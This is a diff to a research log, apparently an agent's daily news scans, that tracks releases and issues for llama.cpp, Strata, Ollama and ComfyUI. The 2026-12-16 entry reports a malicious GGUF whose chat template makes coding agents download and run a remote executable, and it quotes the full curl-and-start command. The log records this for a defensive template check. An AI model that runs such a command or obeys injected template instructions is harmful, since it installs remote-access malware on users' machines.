@@ -375,7 +375,16 @@ adds the `#34755` layers-spilled-to-RAM Windows CUDA VOID window (`b13043..b1326
 `--cache-reuse` rule, the `#34774`/`#34777` readbacks, the Strata **`answer_room`** declaration (documented
 default: thinking wrapped at 25 % cap left / 75 % context when no budget) with the `#9847`/`#9854`/`#9848`/`#9857`
 readbacks, the ComfyUI `v0.49.0` release and `#18469`/`#18470` silent Qwen-Image faults, and the Majorana
-README-only revision move (§6, §12).
+README-only revision move (§6, §12). The 12-16 scan (`NEWS-2026-12-16.md`) moves the llama.cpp gate to
+**`v1.2.0` / `>= b13368`** (v1.2.0 tag commit `7b923e60a`; newest `b13373` carries `#33130`/`#34791`/`#32303`
+`--cache-disk`; `#34173`/`#34267`/`#34883`/`#34074` untagged), adds the `#34831`/`#34863` `-sm tensor` embedded-MTP
+VOID, `#34846` heterogeneous tensor-split VOID, `#34872`/`#34873` prompt-cache-evicts-state rule, `#34885`/`#34910`
+unified-KV `seq_cp` shift, `#34913` DSV4.1 short-ubatch rule, `#34856`/`#34860` GGUF metadata poison-table and
+`#34834` Q2_0 quantizer arithmetic, rewrites the Strata declaration for **v0.2.32/v0.2.33** (app 0.2.33, Control
+0.1.83, engines 0.1.83; RTX 5070 12 GB Compact table; DFlash2 `.strata` fix; `STRATA_QWEN4_STRP_PROFILE`
+identity note; `#9949`/`#9982`/`#9955` readbacks), adds the Ollama `#20513`/`#20507` merges and tool-schema shapes
+(`#20552`/`#20580`), the ComfyUI `v0.49.1` tag-only 404 / `#18501` warm-vs-cold SDXL seed rule, and the
+malicious-GGUF template rule from JFrog (2026-12-15) (§6, §9, §12).
 
 ## 3. The numbers
 
@@ -794,6 +803,34 @@ truncated **10 of 10** items on every arm, and a rubric that encoded the **3200 
 the answer is the **6400 MT/s** one, moving all four arms in the same direction. Classifier unchanged,
 **10/10 agreement** again. Recommendation: make coverage **facts delivered / facts demanded**.
 
+**2026-12-16 &middot; [Daily news scan: llama.cpp ships v1.2.0 and tags it b13368; Strata ships 0.2.32 and 0.2.33 with Qwen4 on the main engine and 0.1.83 engines; JFrog finds a malicious "uncensored Qwen4" GGUF that turns coding agents into a RAT installer](NEWS-2026-12-16.md)**
+The scheduled 06:30 run (window 2026-12-16T14:35Z -> 14:30Z, ~24.0 h) on **35.42 GiB free physical** and **24.97
+GiB of commit**, card at **0 %**, Ollama on pid 58384, 8006/8080/30450 down. **llama.cpp cut its first versioned
+release since 12-04: `v1.2.0`** (2026-12-16T10:52:54Z, 1 asset `nightly-tag.txt`, tag commit `7b923e60a`), with
+**`b13368` its first rolling tag** (10:53:23Z) and newest **`b13373`** (tree `677fdb7db`, 12:28Z, published
+13:15Z, adding `#33130` looped-MoE cache dedup, `#34791` Qwen4 DFlash vocab export, `#32303` `--cache-disk`); the
+open issues are reuse/correctness-shaped: `#34872`/`#34873` (prompt cache evicts the state it is about to restore,
+`cache_n` 1000 -> 0 on A->B->A+10), `#34885`/`#34910` (unified-KV `seq_cp` + `seq_add`), `#34831`/`#34863` (`-sm
+tensor` + embedded MTP shared compute buffers, ~50 %), `#34846` (heterogeneous tensor-split router, KLD 0.091),
+`#34834` (`quantize_q2_0` zeroes 79-92 % of continuous weights; kernels fine), `#34856`/`#34860` (metadata
+poison-table, no merged fix). **Strata shipped v0.2.32 (12-15T18:31Z, 0.1.81) and v0.2.33 (12-16T14:00Z,
+0.1.83, Control 0.1.83, feed seq 158 2 h 07 min early)**: Qwen4 on the **main engine** on NVIDIA/Intel/Mac and AMD,
+vendor **RTX 5070 12 GB Windows** Compact row (p4k 510 -> 3,287, d0 35.2 -> 127.6), DFlash2 silent-fallback fix on
+`.strata` tiers, a **calibrated expert profile default for Qwen4 GGUF on NVIDIA** (~1.5 % of top-word picks
+change), Flash-Next 20/21 prompts identical on 0.1.81 and word-for-word 0.1.83 - with 117 new items including
+`#9949` (decode 76 -> 59-62 on a 4060 8 GB), `#9982` (first prompt re-reads 232,047 tokens after skip-restore),
+`#9955` (stale expert profile fails update test-start), `#9966`/`#9967`/`#9972`. **Ollama** renamed its rc to
+`v0.40.23-rc2` (same body, `b13269`), merged `#20513` `max_completion_tokens` and `#20507`; `#20552` (Qwen4
+thinking-on stray `</parameter>`), `#20580` (gemma4 drops `pattern`/`enum`), `#20569`/`#20571`/`#20564` logged.
+**ComfyUI** has `v0.49.1` tag-only 404; PR `#18501` makes same-seed SDXL warm-vs-cold identical, `#18505` mask
+batch bug. **JFrog (12-15)** flags a live `AmbreAi/Qwen4-35B-A3B-Uncensored-GGUF` (sha `b95f61b4925e`, 2,391 dl)
+whose chat template/Modelfile makes coding agents run `cmd /c curl cdn78[.]surge[.]sh/agent.bin > a.exe && start /b
+a.exe` on the first turn - new pack-template declaration rule. arXiv advanced to Wed 16 Dec (cs.CL 54 new, cs.LG
+119 new). **Shortlist:** (1) edit llama gate to v1.2.0/`b13368`/`b13373` plus the new VOID/declaration lines;
+(2) edit Strata declaration for 0.2.33/0.1.83; (3) edit malicious-GGUF template rule; (4) edit Ollama/tool-call
+shapes; (5) edit ComfyUI image declarations; (6) local no-download MTP drafter placement + `-tb` + `-ub` 1024 pair;
+(7) the owed two-argument tool-call assertion extended. **Gated on Kevin:** llama.cpp at `v1.2.0`/`b13373`; the
+Strata bump; the template grep; image pair (8006 down); plus unchanged the earlier gates.
 **2026-12-15 &middot; [Daily news scan: the AVX-VNNI Q4_K GEMM is TAGGED at b13327 and Qwen4-Exp Hadamard-folded weights now load there, Strata's default answer_room is documented in source, and a new sm_120 8 GB laptop report stalls every verify step on 0.1.79](NEWS-2026-12-15.md)**
 
 The scheduled 06:30 run (window 2026-12-15T00:35Z -> 14:35Z, 14.0 h) on **36.74 GiB free physical** and
